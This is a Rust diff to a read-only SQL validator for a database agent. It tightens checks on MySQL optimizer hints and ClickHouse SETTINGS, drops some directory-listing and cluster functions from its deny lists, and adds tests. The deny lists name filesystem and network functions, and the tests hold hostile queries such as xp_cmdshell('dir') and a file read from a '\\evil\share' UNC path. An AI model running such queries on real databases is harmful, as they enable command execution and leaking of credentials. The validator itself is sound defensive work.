@@ -676,6 +676,8 @@ const BACKSLASH_REFUSAL: &str = "Write a quote inside a text twice (''), not wit
      before it: databases read a backslash in two ways.";
 const RUN_COMMENT_REFUSAL: &str = "Take out the comment that begins with /*! or /*M!: some \
      databases run what is in it.";
+const LIMIT_HINT_REFUSAL: &str = "Take out the optimizer hint that changes a setting or a limit \
+     (SET_VAR, MAX_EXECUTION_TIME, RESOURCE_GROUP, MEMORY_QUOTA), or that holds a quote.";
 const NESTED_COMMENT_REFUSAL: &str =
     "Take out the comment inside a comment: databases read it in two ways.";
 const COMMENT_START_REFUSAL: &str = "Begin a comment with -- and a blank: without the blank, or \
@@ -691,7 +693,7 @@ const ORACLE_ALT_QUOTE_REFUSAL: &str =
 const TRIPLE_QUOTE_REFUSAL: &str =
     "Write a text between single quotes ('), not triple quotes (''' or \"\"\").";
 const CLICKHOUSE_EXTERNAL_REFUSAL: &str =
-    "The query calls an external or filesystem table function, or sets inline SETTINGS, which is not allowed in read-only ClickHouse queries.";
+    "The query calls an external or filesystem table function, or sets a setting that may lift a limit, which is not allowed in read-only ClickHouse queries.";
 const FORBIDDEN_FUNCTION_REFUSAL: &str =
     "The query calls a server-side, filesystem, or network function that is not allowed in read-only queries.";
 const UNICODE_IDENT_REFUSAL: &str =
@@ -705,13 +707,6 @@ pub const FORBIDDEN_SQL_FUNCTIONS_ALWAYS: &[&str] = &[
     "pg_read_binary_file",
     "pg_ls_dir",
     "pg_stat_file",
-    "pg_ls_logdir",
-    "pg_ls_waldir",
-    "pg_ls_archive_statusdir",
-    "pg_ls_tmpdir",
-    "pg_ls_logicalsnapdir",
-    "pg_ls_logicalmapdir",
-    "pg_ls_replslotdir",
     "pg_file_write",
     "pg_file_unlink",
     "pg_file_rename",
@@ -822,8 +817,6 @@ pub const CLICKHOUSE_FORBIDDEN_CALLS: &[&str] = &[
     "urlcluster",
     "remote",
     "remotesecure",
-    "cluster",
-    "clusterallreplicas",
     "s3",
     "s3cluster",
     "s3queue",
@@ -934,12 +927,16 @@ fn skip_line(
 }
 
 /// Skips a `/* ... */` block comment starting at `at`. Refuses the comments that a database runs
-/// (`/*!` MySQL and MariaDB, `/*M!` MariaDB, `/*T!` TiDB, `/*+` MySQL/TiDB/Oracle executable
-/// optimizer hints such as `SET_VAR(max_execution_time=0)`), nested `/*`, and unclosed block
+/// (`/*!` MySQL and MariaDB, `/*M!` MariaDB, `/*T!` TiDB), the MySQL and TiDB optimizer hints
+/// that lift a limit (`/*+ SET_VAR(max_execution_time=0) */`), nested `/*`, and unclosed block
 /// comments.
-fn skip_block_comment(chars: &[char], at: usize) -> Result<usize, &'static str> {
+fn skip_block_comment(
+    chars: &[char],
+    at: usize,
+    dialect: SqlReadOnlyDialect,
+) -> Result<usize, &'static str> {
     let is_run = match chars.get(at + 2) {
-        Some('!' | '+') => true,
+        Some('!') => true,
         Some(letter) => letter.is_ascii_alphabetic() && chars.get(at + 3) == Some(&'!'),
         None => false,
     };
@@ -952,11 +949,34 @@ fn skip_block_comment(chars: &[char], at: usize) -> Result<usize, &'static str> 
             return Err(NESTED_COMMENT_REFUSAL);
         }
         if chars[i] == '*' && chars.get(i + 1) == Some(&'/') {
+            let is_mysql_hint = chars.get(at + 2) == Some(&'+')
+                && matches!(
+                    dialect,
+                    SqlReadOnlyDialect::MySql | SqlReadOnlyDialect::Generic
+                );
+            if is_mysql_hint && hint_lifts_a_limit(&chars[at + 3..i]) {
+                return Err(LIMIT_HINT_REFUSAL);
+            }
             return Ok(i + 2);
         }
         i += 1;
     }
     Err(OPEN_END_REFUSAL)
+}
+
+/// Whether the words of a MySQL or TiDB optimizer hint change a setting or a limit. One with a
+/// quote counts too: `*/` between quotes does not end the hint there.
+fn hint_lifts_a_limit(hint: &[char]) -> bool {
+    let text: String = hint.iter().collect::<String>().to_ascii_lowercase();
+    text.contains(['\'', '"', '`'])
+        || [
+            "set_var",
+            "max_execution_time",
+            "resource_group",
+            "memory_quota",
+        ]
+        .iter()
+        .any(|name| text.contains(name))
 }
 
 /// Skips a SQL Server `[...]` bracketed identifier starting at `at`. A doubled `]]` is an
@@ -1253,7 +1273,7 @@ fn scan_sql_for_dialect(
         }
         if ch == '/' && next == Some('*') {
             out.push(' ');
-            i = skip_block_comment(&chars, i)?;
+            i = skip_block_comment(&chars, i, dialect)?;
             continue;
         }
         if ch == '$'
@@ -1588,11 +1608,11 @@ pub fn check_custom_sql_for_dialect(
     }
     let with_idents = strip_sql_comments_and_string_literals_for_dialect(sql, dialect)
         .map_err(DatabaseAgentRefusal)?;
-    if find_forbidden_sql_function(&with_idents).is_some() {
+    if find_forbidden_sql_function(sql, &with_idents).is_some() {
         return refuse(FORBIDDEN_FUNCTION_REFUSAL);
     }
     if dialect == SqlReadOnlyDialect::ClickHouse
-        && (has_clickhouse_inline_settings(&with_idents)
+        && (sets_clickhouse_limits_inline(&with_idents)
             || has_clickhouse_forbidden_call(&with_idents))
     {
         return refuse(CLICKHOUSE_EXTERNAL_REFUSAL);
@@ -1600,55 +1620,123 @@ pub fn check_custom_sql_for_dialect(
     Ok(sql.to_string())
 }
 
-/// Whether comment-and-string-stripped SQL (preserving unquoted identifiers, including MSSQL
-/// `[...]`) references a forbidden server-side/filesystem/network function, system procedure
-/// (`sp_*`/`xp_*`), or Snowflake `SYSTEM$*` helper.
-pub fn find_forbidden_sql_function(with_idents: &str) -> Option<&str> {
-    for (at, word) in ascii_words(with_idents) {
+/// The forbidden server-side, filesystem or network function that `sql` calls: one of
+/// [`FORBIDDEN_SQL_FUNCTIONS_ALWAYS`], a quoted system procedure (`sp_*`/`xp_*`; unquoted ones are
+/// words that write) or a Snowflake `SYSTEM$*` helper. `with_idents` is `sql` with its comments and
+/// strings blanked and its quoted identifiers kept. A table or a column of such a name is no call.
+pub fn find_forbidden_sql_function<'a>(sql: &str, with_idents: &'a str) -> Option<&'a str> {
+    ascii_words(with_idents).into_iter().find_map(|(at, word)| {
         let lower = word.to_ascii_lowercase();
-        if (lower.starts_with("xp_") || lower.starts_with("sp_")) && lower.len() > 3 {
-            return Some(word);
-        }
-        if lower == "system" && with_idents[at + word.len()..].starts_with('$') {
-            return Some(word);
-        }
-        if FORBIDDEN_SQL_FUNCTIONS_ALWAYS.contains(&lower.as_str()) {
-            return Some(word);
+        let after = &with_idents[at + word.len()..];
+        let is_forbidden = if lower == "system" && after.starts_with('$') {
+            true
+        } else if lower == READS_EVENT_FILES {
+            is_forbidden_sql_call(&lower, after) && !reads_event_files_of_its_own(sql, after)
+        } else {
+            is_forbidden_sql_call(&lower, after)
+        };
+        is_forbidden.then_some(word)
+    })
+}
+
+/// Whether `name` (in lower case), with `after` behind it, calls a function no read may call.
+/// Oracle calls some without parentheses, as a member of their package.
+pub fn is_forbidden_sql_call(name: &str, after: &str) -> bool {
+    let after = after.trim_start();
+    if after.starts_with('(') {
+        return FORBIDDEN_SQL_FUNCTIONS_ALWAYS.contains(&name)
+            || ((name.starts_with("xp_") || name.starts_with("sp_")) && name.len() > 3);
+    }
+    after.starts_with('.') && FORBIDDEN_ORACLE_MEMBER_PACKAGES.contains(&name)
+}
+
+/// SQL Server's reader of extended event files, which monitors of deadlocks call.
+const READS_EVENT_FILES: &str = "fn_xe_file_target_read_file";
+
+/// Whether the call of [`READS_EVENT_FILES`] with `after` behind its name names the files in a
+/// text of its own, and no text of the query names another computer: SQL Server would sign in
+/// there.
+fn reads_event_files_of_its_own(sql: &str, after: &str) -> bool {
+    let Some(first) = after.trim_start().strip_prefix('(').map(str::trim_start) else {
+        return false;
+    };
+    let first = first.strip_prefix(['N', 'n']).unwrap_or(first);
+    first
+        .strip_prefix("''")
+        .is_some_and(|rest| rest.trim_start().starts_with([',', ')']))
+        && !sql.contains("\\\\")
+        && !sql.contains("//")
+        && !sql.contains("\\/")
+        && !sql.contains("/\\")
+}
+
+/// The settings a ClickHouse query may set itself (`SETTINGS final = 1`): how it is read, and
+/// never what it may do or how much it may take.
+const CLICKHOUSE_INLINE_SETTINGS: [&str; 17] = [
+    "aggregate_functions_null_for_empty",
+    "any_join_distinct_right_table_keys",
+    "distributed_product_mode",
+    "final",
+    "force_index_by_date",
+    "force_primary_key",
+    "group_by_use_nulls",
+    "join_algorithm",
+    "join_use_nulls",
+    "max_threads",
+    "optimize_aggregation_in_order",
+    "optimize_move_to_prewhere",
+    "optimize_read_in_order",
+    "prefer_localhost_replica",
+    "session_timezone",
+    "skip_unavailable_shards",
+    "transform_null_in",
+];
+
+/// Whether comment-and-string-stripped ClickHouse SQL (with quoted identifiers unquoted) sets
+/// anything but [`CLICKHOUSE_INLINE_SETTINGS`] in a `SETTINGS <name> = ..., <name> = ...` clause.
+pub fn sets_clickhouse_limits_inline(with_idents: &str) -> bool {
+    ascii_words(with_idents)
+        .into_iter()
+        .filter(|(_, word)| word.eq_ignore_ascii_case("settings"))
+        .any(|(at, word)| {
+            let mut rest = with_idents[at + word.len()..].trim_start();
+            loop {
+                let name_length = rest
+                    .bytes()
+                    .take_while(|byte| byte.is_ascii_alphanumeric() || matches!(byte, b'_' | b'.'))
+                    .count();
+                let (name, after) = rest.split_at(name_length);
+                let after = after.trim_start();
+                // `custom . flag` too: whatever is assigned and is not of the list.
+                let is_known =
+                    CLICKHOUSE_INLINE_SETTINGS.contains(&name.to_ascii_lowercase().as_str());
+                if name.is_empty() {
+                    return false;
+                }
+                if after.starts_with('.') || (after.starts_with('=') && !is_known) {
+                    return true;
+                }
+                let Some(next) = after_the_next_comma(after) else {
+                    return false;
+                };
+                rest = next.trim_start();
+            }
+        })
+}
+
+/// What follows the next comma of `text` outside parentheses, or `None` where they close or the
+/// text ends first.
+fn after_the_next_comma(text: &str) -> Option<&str> {
+    let mut depth = 0u32;
+    for (at, byte) in text.bytes().enumerate() {
+        match byte {
+            b'(' | b'[' | b'{' => depth += 1,
+            b')' | b']' | b'}' => depth = depth.checked_sub(1)?,
+            b',' if depth == 0 => return Some(&text[at + 1..]),
+            _ => {}
         }
     }
     None
-}
-
-/// Whether comment-and-string-stripped ClickHouse SQL (with quoted identifiers unquoted) contains
-/// an inline `SETTINGS <name>[.<subname>] = ...` clause.
-pub fn has_clickhouse_inline_settings(with_idents: &str) -> bool {
-    let words = ascii_words(with_idents);
-    for (idx, &(_, word)) in words.iter().enumerate() {
-        if !word.eq_ignore_ascii_case("settings") {
-            continue;
-        }
-        let Some(&(next_at, next_word)) = words.get(idx + 1) else {
-            continue;
-        };
-        let mut cursor = next_at + next_word.len();
-        let mut after_next = with_idents[cursor..].trim_start();
-        while let Some(rest) = after_next.strip_prefix('.') {
-            let trimmed = rest.trim_start();
-            let seg_len = trimmed
-                .bytes()
-                .take_while(|b| b.is_ascii_alphanumeric() || *b == b'_')
-                .count();
-            if seg_len == 0 {
-                break;
-            }
-            cursor = with_idents.len() - trimmed.len() + seg_len;
-            after_next = with_idents[cursor..].trim_start();
-        }
-        if after_next.starts_with('=') {
-            return true;
-        }
-    }
-    false
 }
 
 /// Whether comment-and-string-stripped ClickHouse SQL (preserving quoted identifiers) calls an
@@ -2003,6 +2091,59 @@ mod tests {
             reference_column_name: None,
             custom_sql: None,
             sample_percent: None,
+        }
+    }
+
+    /// Names of forbidden functions as tables and columns, functions that only list, hints that
+    /// lift no limit and settings of how a query is read.
+    #[test]
+    fn reading_that_only_looks_like_more_is_let_through() {
+        use SqlReadOnlyDialect::{ClickHouse, MsSql, MySql, Oracle, Postgres};
+        for (sql, dialect) in [
+            ("SELECT count(*) FROM http_request", Postgres),
+            ("SELECT read_files, xmltype FROM jobs", MySql),
+            ("SELECT [sp_id], [xp_total] FROM players", MsSql),
+            ("SELECT \"xp_total\" FROM players", Postgres),
+            ("SELECT sum(size) FROM pg_ls_waldir()", Postgres),
+            (
+                "SELECT count(*) FROM sys.fn_xe_file_target_read_file(N'system_health*.xel', NULL, NULL, NULL)",
+                MsSql,
+            ),
+            ("SELECT /*+ INDEX(e idx) */ 1 FROM e", Oracle),
+            ("SELECT /*+ SeqScan(e) */ 1 FROM e", Postgres),
+            ("SELECT /*+ NO_ICP(e) */ 1 FROM e", MySql),
+            ("SELECT count() FROM e SETTINGS max_threads = 2, final = 1", ClickHouse),
+            ("SELECT count() FROM clusterAllReplicas('c', system.parts)", ClickHouse),
+        ] {
+            assert_eq!(
+                check_custom_sql_for_dialect(sql, dialect).map_err(|refusal| refusal.0),
+                Ok(sql.to_string()),
+                "{sql}"
+            );
+        }
+        for (sql, dialect) in [
+            ("SELECT * FROM http_request ('http://x')", Postgres),
+            ("SELECT [xp_cmdshell] ('dir')", MsSql),
+            ("SELECT utl_inaddr.get_host_name FROM dual", Oracle),
+            (
+                "SELECT * FROM sys.fn_xe_file_target_read_file('\\\\evil\\share\\a.xel', NULL, NULL, NULL)",
+                MsSql,
+            ),
+            (
+                "SELECT * FROM sys.fn_xe_file_target_read_file(CONCAT(CHAR(92), CHAR(92), 'evil'), NULL, NULL, NULL)",
+                MsSql,
+            ),
+            ("SELECT /*+ MAX_EXECUTION_TIME(0) */ 1", MySql),
+            ("SELECT /*+ INDEX(`*/` x) */ 1", MySql),
+            ("SELECT 1 SETTINGS max_threads = 2, readonly = 0", ClickHouse),
+            ("SELECT 1 SETTINGS final, max_execution_time = 0", ClickHouse),
+            ("SELECT 1 SETTINGS max_threads = [1, 2], max_memory_usage = 0", ClickHouse),
+            ("SELECT * FROM clusterAllReplicas('c', url('http://x'))", ClickHouse),
+        ] {
+            assert!(
+                check_custom_sql_for_dialect(sql, dialect).is_err(),
+                "must refuse: {sql}"
+            );
         }
     }
 
